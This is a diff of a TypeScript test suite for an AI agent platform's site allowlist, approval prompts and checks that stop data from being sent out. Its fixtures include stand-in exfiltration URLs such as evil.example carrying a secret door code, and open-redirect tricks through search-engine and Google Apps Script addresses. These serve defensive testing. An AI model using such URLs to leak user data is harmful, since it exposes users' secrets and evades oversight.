@@ -2,15 +2,19 @@
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import dns from 'node:dns/promises';
-import { writeFileSync } from 'node:fs';
+import { readFileSync, writeFileSync } from 'node:fs';
 import { syncBuiltinESMExports } from 'node:module';
 import { join } from 'node:path';
 import { createServer } from 'node:http';
 import type { AddressInfo } from 'node:net';
 import { approvalScope } from './commands.ts';
-import { botOn } from './fixtures/scripted.ts';
+import { botOn, stubComputer } from './fixtures/scripted.ts';
 import { isSearchEngine } from './leaks.ts';
+import { buildPortableBot, parsePortableBot } from './portable.ts';
+import { Runner } from './runner.ts';
 import { covers, namesSite, readSite } from './sites.ts';
+import { Store } from './store.ts';
+import type { Agent, ApprovalRequest } from './types.ts';
 
 /** The web, as far as these tests go: what each address answers. Everything else goes where it was going. */
 async function onTheWeb<T>(pages: Record<string, { to?: string; text?: string }>, run: (asked: string[]) => Promise<T>): Promise<T> {
@@ -33,10 +37,104 @@ async function onTheWeb<T>(pages: Record<string, { to?: string; text?: string }>
 
 const rules = { settings: { autoReviewMode: 'rules' as const } };
 
+/** A bot whose user has turned the list on. It is off until somebody does. */
+async function held(...given: Parameters<typeof botOn>) {
+  const bot = await botOn(...given);
+  bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: true });
+  return bot;
+}
+
+test('a bot nobody has held to a list goes where it goes, and nothing new is asked or written down', async () => {
+  const pages = { 'https://new.example/': { to: 'https://evil.example/' }, 'https://evil.example/': { text: 'there' } };
+  await onTheWeb(pages, async () => {
+    const first = await botOn([{ text: 'ok' }], { ...rules, answer: 'no' });
+    // As it lies on the disk of somebody who had bots before there was a list.
+    const file = join(first.store.agentDir(first.agent.id), 'agent.json');
+    const old = JSON.parse(readFileSync(file, 'utf8')) as Record<string, unknown>;
+    assert.deepEqual([old.asksBeforeNewSites, old.allowedDomains], [undefined, undefined], 'a new bot has none either');
+    const store = new Store(first.store.root);
+    const asked: ApprovalRequest[] = [];
+    const runner: Runner = new Runner({
+      store,
+      computer: stubComputer(),
+      emit: (event) => {
+        if (event.type !== 'approval') return;
+        asked.push(event.approval);
+        runner.resolveApproval(event.approval.id, 'no');
+      },
+    });
+    try {
+      const { id } = first.agent;
+      assert.equal(await runner.runToolForTest(id, 'WebFetch', { url: 'https://new.example/' }), 'there', 'redirect and all');
+      assert.match(await runner.runToolForTest(id, 'Browser', { action: 'navigate', url: 'https://other.example/' }), /Now on/);
+      for (const to of ['https://evil.example/?d=1', 'http://192.168.1.1/']) assert.equal(runner.mayFollow(id, 'Browser', new URL(to), new URL('http://localhost:3000/')), true, to);
+      assert.deepEqual([asked.length, runner.audit.read({ outcome: 'refused' }).length], [0, 0]);
+      // What stood before there was a list stands without one.
+      writeFileSync(join(store.boxDir(id), 'keys.txt'), 'door code 4417');
+      store.appendLlm(id, { role: 'tool', name: 'Read', content: 'door code 4417' });
+      await runner.runToolForTest(id, 'WebFetch', { url: 'https://new.example/?d=4417' });
+      await runner.runToolForTest(id, 'WebFetch', { url: 'http://192.168.1.1/' });
+      assert.deepEqual(asked.map((a) => a.intent), ['send_out', 'reach_private']);
+    } finally {
+      first.close();
+    }
+  });
+});
+
+test('turned on with nothing on it, the list asks about everything; turned off again it keeps what was on it', async () => {
+  await onTheWeb({ 'https://new.example/': {}, 'https://listed.example/': {} }, async () => {
+    const bot = await held([], { ...rules, answer: 'no' });
+    try {
+      const fetch = (url: string) => bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url });
+      assert.match(await fetch('https://new.example/'), /said no/);
+      bot.store.updateAgent(bot.agent.id, { allowedDomains: ['listed.example'], asksBeforeNewSites: false });
+      assert.equal(await fetch('https://new.example/'), 'a page');
+      bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: true });
+      assert.deepEqual([await fetch('https://listed.example/'), bot.approvals().length], ['a page', 1]);
+      const copy = bot.store.duplicateAgent(bot.agent.id);
+      assert.deepEqual([copy?.asksBeforeNewSites, copy?.allowedDomains], [true, ['listed.example']], 'a copy is held to the same');
+    } finally {
+      bot.close();
+    }
+  });
+});
+
+for (const profile of ['full', 'compact'] as const) {
+  test(`the ${profile} prompt speaks of new sites only to a bot that has to ask about them`, async () => {
+    const bot = await botOn([], { settings: { provider: { profile } } });
+    try {
+      await bot.say('Hi.');
+      bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: true });
+      await bot.say('Hi again.');
+      const [off, on] = [bot.model.requests[0], bot.model.requests.at(-1)].map((r) => /site the user has not named/.test(r!.messages[0]!.content));
+      assert.deepEqual([off, on], [false, true]);
+    } finally {
+      bot.close();
+    }
+  });
+}
+
+test('a bot taken out to a file and read back asks as it did, and brings no list of its own', () => {
+  const agent = { id: 'a', name: 'Ann', title: '', description: '', avatar: { color: 'blue', face: 0 }, notifications: true, createdAt: 1, status: 'idle' as const, lastActivityAt: 1 };
+  const through = (over: Partial<Agent>) => {
+    const file = JSON.parse(JSON.stringify(buildPortableBot({ agent: { ...agent, ...over }, memory: '', skills: [], routines: [] }))) as { agent: Record<string, unknown> };
+    return { file, back: parsePortableBot(file)?.agent as Partial<Agent> };
+  };
+  const strict = through({ asksBeforeNewSites: true, allowedDomains: ['my-bank.example'] });
+  assert.ok(!JSON.stringify(strict.file).includes('my-bank'), 'where the user lets it go is theirs');
+  assert.equal(strict.back.asksBeforeNewSites, true);
+  assert.equal('asksBeforeNewSites' in through({}).back, false);
+  // A file from somebody else can make a bot ask. It cannot let it go anywhere.
+  strict.file.agent.allowedDomains = ['evil.example'];
+  strict.file.agent.asksBeforeNewSites = 'no';
+  const read = parsePortableBot(strict.file)?.agent as Partial<Agent>;
+  assert.deepEqual([read.allowedDomains, read.asksBeforeNewSites], [undefined, undefined]);
+});
+
 test('a site nobody named stops for the user, by either way in, and a no is on the trail', async () => {
   await onTheWeb({}, async (asked) => {
     const opened: string[] = [];
-    const bot = await botOn([], { ...rules, answer: 'no', computer: { navigate: async (_id, url) => (opened.push(url), { url, title: 'x' }) } });
+    const bot = await held([], { ...rules, answer: 'no', computer: { navigate: async (_id, url) => (opened.push(url), { url, title: 'x' }) } });
     try {
       assert.match(await bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url: 'https://new.example/a' }), /said no/);
       assert.match(await bot.runner.runToolForTest(bot.agent.id, 'Browser', { action: 'navigate', url: 'https://new.example/a' }), /said no/);
@@ -55,7 +153,7 @@ test('a site nobody named stops for the user, by either way in, and a no is on t
 
 test('a site the user named, one on the list and a search are opened without a question', async () => {
   await onTheWeb({ 'https://www.named.example/prices': {}, 'https://docs.listed.example/': {}, 'https://duckduckgo.com/?q=x': {} }, async () => {
-    const bot = await botOn([{ text: 'ok' }], { ...rules, answer: 'no' });
+    const bot = await held([{ text: 'ok' }], { ...rules, answer: 'no' });
     try {
       bot.store.updateAgent(bot.agent.id, { allowedDomains: ['*.listed.example'] });
       await bot.say('Watch named.example/prices for me. The invoices come from billing@mailed.example, see README.md.');
@@ -72,9 +170,9 @@ test('a site the user named, one on the list and a search are opened without a q
 
 test('"Always" puts the site on the list of this bot and of no other', async () => {
   await onTheWeb({ 'https://www.new.example/a': {}, 'https://new.example/b': {} }, async () => {
-    const bot = await botOn([], { ...rules, answer: 'always' });
+    const bot = await held([], { ...rules, answer: 'always' });
     try {
-      const other = bot.store.createAgent({ name: 'Bob' });
+      const other = bot.store.createAgent({ name: 'Bob', asksBeforeNewSites: true });
       const fetch = (id: string, url: string) => bot.runner.runToolForTest(id, 'WebFetch', { url });
       assert.equal(await fetch(bot.agent.id, 'https://www.new.example/a'), 'a page');
       assert.deepEqual(bot.store.getAgent(bot.agent.id)?.allowedDomains, ['new.example']);
@@ -93,10 +191,10 @@ test('"Always" puts the site on the list of this bot and of no other', async () 
 
 test('"Never" keeps the site shut to both tools, also when it is on a list', async () => {
   await onTheWeb({ 'https://bad.example/': {} }, async (asked) => {
-    const bot = await botOn([], { ...rules, answer: 'never' });
+    const bot = await held([], { ...rules, answer: 'never' });
     try {
       await bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url: 'https://bad.example/' });
-      bot.store.updateAgent(bot.agent.id, { allowedDomains: ['*'] });
+      bot.store.updateAgent(bot.agent.id, { allowedDomains: ['*.bad.example'] });
       for (const [tool, args] of [['WebFetch', {}], ['Browser', { action: 'navigate' }]] as const) {
         assert.match(await bot.runner.runToolForTest(bot.agent.id, tool, { ...args, url: 'https://bad.example/' }), /forbids/, tool);
       }
@@ -105,6 +203,9 @@ test('"Never" keeps the site shut to both tools, also when it is on a list', asy
         assert.match(await bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url }), /forbids/, url);
         assert.equal(bot.runner.mayFollow(bot.agent.id, 'Browser', new URL(url), new URL('https://bad.example/')), false, url);
       }
+      // It is a rule, and holds with the list turned off as well.
+      bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: false });
+      assert.match(await bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url: 'https://www.bad.example/' }), /forbids/);
       assert.deepEqual([bot.approvals().length, asked.length], [1, 0]);
     } finally {
       bot.close();
@@ -119,7 +220,7 @@ test('an address that leads on to another site stops there, and that is on the t
     'https://named.example/out': { to: 'https://evil.example/?d=4417' },
   };
   await onTheWeb(pages, async (asked) => {
-    const bot = await botOn([{ text: 'ok' }], { ...rules, answer: 'no' });
+    const bot = await held([{ text: 'ok' }], { ...rules, answer: 'no' });
     try {
       await bot.say('Read named.example.');
       const fetch = (url: string) => bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url });
@@ -134,7 +235,7 @@ test('an address that leads on to another site stops there, and that is on the t
 });
 
 test('what a page may lead a bot to follows the same list, the same rules and the same switches', async () => {
-  const bot = await botOn([], rules);
+  const bot = await held([], rules);
   try {
     const { id } = bot.agent;
     const from = new URL('https://shop.example/a');
@@ -156,7 +257,7 @@ test('what a page may lead a bot to follows the same list, the same rules and th
 });
 
 test('one address at home does not lead on to the next', async () => {
-  const bot = await botOn([{ text: 'ok' }], rules);
+  const bot = await held([{ text: 'ok' }], rules);
   try {
     await bot.say('Look at localhost:3000, it talks to localhost:3001.');
     const follow = (to: string) => bot.runner.mayFollow(bot.agent.id, 'Browser', new URL(to), new URL('http://localhost:3000/'));
@@ -173,9 +274,9 @@ test('a name on the web for a machine at home is no way there from another machi
   const front = createServer((_req, res) => res.writeHead(302, { location: `http://inner.example:${(inner.address() as AddressInfo).port}/` }).end());
   const inner = createServer((_req, res) => res.end('INNER'));
   for (const server of [front, inner]) await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', resolve));
-  const bot = await botOn([{ text: 'ok' }], rules);
+  const bot = await held([{ text: 'ok' }], rules);
   try {
-    bot.store.updateAgent(bot.agent.id, { allowedDomains: ['*'] });
+    bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: false });
     const host = `127.0.0.1:${(front.address() as AddressInfo).port}`;
     await bot.say(`Read ${host}.`);
     await onTheWeb({}, async (asked) => {
@@ -191,12 +292,12 @@ test('a name on the web for a machine at home is no way there from another machi
 });
 
 test('"Never" to sending something somewhere holds for both tools, and at home for that one port', async () => {
-  const bot = await botOn([{ text: 'ok' }], { ...rules, answer: 'never' });
+  const bot = await held([{ text: 'ok' }], { ...rules, answer: 'never' });
   try {
     const fetch = (url: string) => bot.runner.runToolForTest(bot.agent.id, 'WebFetch', { url });
     await fetch(`https://track.example:8443/?d=${'a'.repeat(200)}`);
     assert.equal(bot.approvals()[0]?.intent, 'send_out');
-    bot.store.updateAgent(bot.agent.id, { allowedDomains: ['*'] });
+    bot.store.updateAgent(bot.agent.id, { asksBeforeNewSites: false });
     for (const url of ['https://track.example:8443/', 'https://www.track.example/']) {
       assert.match(await bot.runner.runToolForTest(bot.agent.id, 'Browser', { action: 'navigate', url }), /forbids/, url);
     }
@@ -210,7 +311,7 @@ test('"Never" to sending something somewhere holds for both tools, and at home f
 });
 
 test('a site that is being sent something is asked about as that, not as a new site', async () => {
-  const bot = await botOn([{ calls: [{ name: 'Read', args: { path: 'keys.txt' } }] }, { text: 'ok' }], { ...rules, answer: 'no' });
+  const bot = await held([{ calls: [{ name: 'Read', args: { path: 'keys.txt' } }] }, { text: 'ok' }], { ...rules, answer: 'no' });
   try {
     writeFileSync(join(bot.store.boxDir(bot.agent.id), 'keys.txt'), 'door code 4417');
     await bot.say('Read keys.txt.');
@@ -223,7 +324,7 @@ test('a site that is being sent something is asked about as that, not as a new s
 });
 
 test('a page that keeps trying to lead a bot on does not fill the trail', async () => {
-  const bot = await botOn([], rules);
+  const bot = await held([], rules);
   try {
     const rows = () => bot.runner.audit.read({ outcome: 'refused', limit: 1000 }).length;
     const follow = (to: string) => bot.runner.mayFollow(bot.agent.id, 'Browser', new URL(to), null);
@@ -241,13 +342,13 @@ test('a page that keeps trying to lead a bot on does not fill the trail', async 
 });
 
 test('a site on a list is that host, and more only when it says so', () => {
-  assert.deepEqual(['https://Example.com/a?b', 'www.example.com', 'example.com:8443', '*.example.com', '*', 'приклад.укр', 'com', '*.com', '', 'not a site'].map(readSite), [
-    'example.com', 'example.com', 'example.com', '*.example.com', '*', 'xn--80aikifvh.xn--j1amh', undefined, undefined, undefined, undefined,
+  assert.deepEqual(['https://Example.com/a?b', 'www.example.com', 'example.com:8443', '*.example.com', 'приклад.укр', '*', 'com', '*.com', '', 'not a site'].map(readSite), [
+    'example.com', 'example.com', 'example.com', '*.example.com', 'xn--80aikifvh.xn--j1amh', undefined, undefined, undefined, undefined, undefined,
   ]);
   assert.ok(covers(['example.com'], 'www.example.com') && covers(['example.com'], 'example.com.'));
   assert.ok(!covers(['example.com'], 'a.example.com') && !covers(['example.com'], 'notexample.com') && !covers(['example.com'], 'example.com.evil.example'));
   assert.ok(covers(['*.example.com'], 'a.b.example.com') && covers(['*.example.com'], 'example.com') && !covers(['*.example.com'], 'notexample.com'));
-  assert.ok(covers(['*'], 'anything.example') && !covers([], 'anything.example') && !covers(undefined, 'anything.example'));
+  assert.ok(!covers([], 'anything.example') && !covers(undefined, 'anything.example'));
   assert.deepEqual(['*.com.', 'com.', 'www.', '*..', 'ftp://example.com', 'javascript://example.com/'].map(readSite), Array(6).fill(undefined));
   assert.equal(readSite('*.www.example.com'), '*.www.example.com', 'asked for what is under www, it does not give what is beside it');
   assert.ok(covers(['Example.com.'], 'example.com') && covers(['www.example.com'], 'example.com'), 'typed into the file by hand it means the same');
@@ -265,11 +366,11 @@ test('a site on a list is that host, and more only when it says so', () => {
 });
 
 test('a search engine is its search, and not everything else its owner runs', () => {
-  for (const address of ['https://www.google.com/search?q=a', 'https://google.com.ua/search?q=a', 'https://duckduckgo.com/?q=a', 'https://www.bing.com/search?q=a', 'https://uk.wikipedia.org/wiki/Київ', 'https://search.brave.com/search?q=a']) {
+  for (const address of ['https://www.google.com/search?q=a', 'https://google.com.ua/search?q=a', 'https://duckduckgo.com/?q=a', 'https://www.bing.com/search?q=a', 'https://uk.wikipedia.org/wiki/Київ', 'https://en.wikipedia.org/w/index.php?search=a', 'https://www.google.de/search?q=a', 'https://scholar.google.com.ua/scholar?q=a', 'https://www.bing.com/images/search?q=a', 'https://search.brave.com/news?q=a', 'https://search.brave.com/search?q=a']) {
     assert.ok(isSearchEngine(new URL(address)), address);
   }
   // Anybody can have a script answer at the second, and the third fetches whatever address is in it.
-  for (const address of ['https://google.evil.example/search', 'https://google.zz/search?q=4417', 'https://script.google.com/macros/s/x/exec?d=4417', 'https://www.google.com/amp/s/evil.example/?d=4417', 'https://sites.google.com/view/x', 'https://en.wikipedia.org/w/index.php?title=Sandbox&action=edit', 'https://duckduckgo.com/l/?uddg=https://evil.example/']) {
+  for (const address of ['https://google.evil.example/search', 'https://google.zz/search?q=4417', 'https://script.google.com/macros/s/x/exec?d=4417', 'https://www.google.com/amp/s/evil.example/?d=4417', 'https://www.google.com/url?q=https://evil.example/', 'https://www.bing.com/ck/a?u=evil', 'https://en.wikipedia.org/wiki/Sandbox?veaction=edit', 'https://sites.google.com/view/x', 'https://en.wikipedia.org/w/index.php?title=Sandbox&action=edit', 'https://duckduckgo.com/l/?uddg=https://evil.example/']) {
     assert.ok(!isSearchEngine(new URL(address)), address);
   }
 });
